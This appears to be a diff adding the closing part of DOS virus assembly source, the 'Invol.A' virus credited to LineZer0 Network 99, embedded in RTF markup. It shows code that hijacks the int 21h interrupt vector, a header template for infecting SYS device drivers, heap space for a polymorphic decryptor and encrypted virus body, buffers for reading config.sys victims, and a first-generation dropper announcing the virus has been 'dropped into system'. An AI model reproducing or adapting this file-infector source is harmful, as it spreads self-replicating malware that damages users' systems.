+\par 
+\par \tab \tab cli\tab \tab \tab \tab ; Disable interrupts
+\par                 mov     ax,0
+\par                 mov     ds,ax                   ; DS=0 (IVT segment)
+\par                 mov     bx,21h*4                ; BX=offset of int21h vect
+\par                 mov     ax,[bx]                 ; AX=offset of int21h
+\par                 mov     cs:org_int21h_offs+sys_header, ax     ; save it!
+\par                 mov     ax,[bx+2]               ; AX=segment of int21h
+\par                 mov     cs:org_int21h_segm+sys_header, ax     ; save it!
+\par                 mov     ax, offset new_int21h+sys_header      ; AX=new offd
+\par                 mov     [bx],ax                 ; set int21h offset to vir
+\par                 mov     [bx+2],cs               ; set int21h segment to vir
+\par 
+\par                 mov     ax, offset jmp_org_intr+sys_header ; new intr rout
+\par                 mov     word ptr cs:[8],ax      ; set new intr routine ofs
+\par \tab \tab sti\tab \tab \tab \tab ; Enable interrupts
+\par 
+\par                 pop     ds                      ; restore registers
+\par \tab \tab pop\tab bx
+\par \tab \tab pop\tab ax
+\par                 jmp     short jmp_org_intr      ; jump to host's intr rout
+\par 
+\par 
+\par ; in the following area the new SYS header for infected files is created
+\par 
+\par new_sys_header:
+\par new_sys_marker  dd      -1
+\par new_sys_attribs dw      0A000h
+\par new_sys_strat   dw      offset virus_strategy_routine + sys_header
+\par new_sys_intr    dw      offset virus_interrupt_routine + sys_header
+\par new_sys_name:                           ; this already belongs to the heap
+\par new_sys_infected EQU word ptr $+8       ; this also belongs to the heap
+\par 
+\par host_length     EQU word ptr $+10       ; this also belongs to the heap
+\par 
+\par end_static:
+\par 
+\par ; PLEASE NOTE: the following is the heap. This array is used for both
+\par ; storing variables, the polymorphic decryption routine, the encrypted
+\par ; virus body and the saved Commandline. The variables are in a very chaotic
+\par ; order, some are even used for two completely different things...
+\par 
+\par decryptor_start:
+\par 
+\par filelength_hi   dw      ?
+\par filelength_lo   dw      ?
+\par 
+\par exe_header:
+\par exe_id          dw      ?
+\par mod512          dw      ?
+\par div512          dw      ?
+\par                 dw      ?
+\par header_size     dw      ?
+\par commandline:
+\par mini_para       dw      ?
+\par                 dw      ?
+\par ss_start        dw      ?
+\par sp_start        dw      ?
+\par crc             dw      ?
+\par ip_start        dw      ?
+\par cs_start        dw      ?
+\par 
+\par encryption_buffer:
+\par 
+\par infection_mark  dw      ?                       ; two byte read buffer
+\par                 dw      ?                       ; unused var
+\par size_config_sys dw      ?     
+\par                 dw      ?                       ; unused var
+\par 
+\par org (offset commandline+80h)
+\par stack_alignment:
+\par org (((stack_alignment - start) / 16 ) + 1) * 16
+\par stack_space     db      256 dup(?)              ; place for new EXE stack
+\par top_of_stack:
+\par 
+\par 
+\par ; the following buffer is used to read in config.sys and SYS file victims
+\par 
+\par buffer:
+\par host_sys_marker  dd      ?
+\par host_sys_attribs dw      ?
+\par host_strat_offs  dw      ?
+\par host_intr_offs   dw      ?
+\par host_sys_name    db      8 dup(?)
+\par host_inf_marker  dw      ?
+\par host_code:
+\par 
+\par ; -------------- END VIRUS SOURCE CODE ------------------------------------
+\par 
+\par ; -------------- FIRST GENERATION DROPPER ---------------------------------
+\par first_gen_dropper:
+\par                 mov     bp,ds                   ; BP=DS (PSP address)
+\par 
+\par                 push    cs cs                   ; ES=DS=CS
+\par                 pop     ds es
+\par 
+\par                 mov     ah,9                    ; display message
+\par                 mov     dx,offset dropper_message
+\par                 int     21h
+\par 
+\par                 JMP     virus_start
+\par 
+\par dropper_message db "Invol.A virus dropped into system.", 0Dh, 0Ah, "$"
+\par 
+\par end first_gen_dropper
+\par 
+\par =-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+\par 
+\par }
+ 
